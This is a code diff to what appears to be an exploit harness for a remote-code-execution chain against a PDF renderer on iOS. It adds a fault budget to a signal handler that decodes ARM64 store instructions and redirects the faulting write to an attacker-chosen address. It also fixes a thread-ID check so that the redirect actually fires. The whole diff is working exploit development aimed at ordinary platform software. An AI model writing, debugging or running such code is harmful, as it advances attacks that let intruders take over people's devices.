@@ -153,6 +153,13 @@ static int render_pdf(const char *path) {
 static volatile int       g_rce_mode = 0;
 static volatile uintptr_t g_rce_target = 0;
 static volatile int       g_rce_redirected = 0;
+// A fault budget for the handler.  Without it a geometry whose store cannot be
+// redirected (decode fails, or the redirected target faults again) makes the
+// handler return, the instruction re-fault, and the loop spin forever inside
+// render_pdf - which is exactly what the RCE chain did for 3+ minutes with no
+// output at all.  Past the budget the handler longjmps back to the probe.
+static volatile int       g_faults = 0;
+#define RCE_FAULT_MAX 48
 
 // ARM64 STR decoder: immediate (integer 0x39 / SIMD-FP 0x3D / STUR 0x38) and
 // register (SIMD-FP 0x3C, option==3 && S==1 - the iOS 27 form).
@@ -197,6 +204,14 @@ static volatile uintptr_t   g_page = 0;
 static void force_handler(int sig, siginfo_t *si, void *uc) {
     if (g_in_h) { signal(sig, SIG_DFL); return; }
     if (!g_in_probe || !pthread_equal(pthread_self(), (pthread_t)g_tid)) { signal(sig, SIG_DFL); return; }
+    // Hard bail: past the fault budget, leave the store alone and return to the
+    // probe instead of re-executing a faulting instruction forever.
+    if (++g_faults > RCE_FAULT_MAX) {
+        AvePost([NSString stringWithFormat:@"112611 RCE: fault budget %d exhausted - bailing out",
+                  RCE_FAULT_MAX]);
+        g_in_h = 0;
+        siglongjmp(g_jb, 1);
+    }
     g_in_h = 1;
     uintptr_t far = (uintptr_t)si->si_addr;
     ucontext_t *u = (ucontext_t *)uc;
@@ -418,6 +433,11 @@ NSString *ModShading5RCE(void) {
                 AvePost(@"112611 RCE: write_pdf4 failed");
                 continue;
             }
+            // g_tid is what the handler matches pthread_self() against.  Only
+            // ModShading5Force used to set it, so in the RCE chain the handler
+            // always took the SIG_DFL branch and the redirect never happened.
+            g_tid = (volatile pthread_t)pthread_self();
+            g_faults = 0;
             g_rce_mode = 1;
             g_rce_target = d0_addr + len_offs[li];
             g_rce_redirected = 0; g_sig = 0; g_far = 0; g_pc = 0; g_esr = 0;
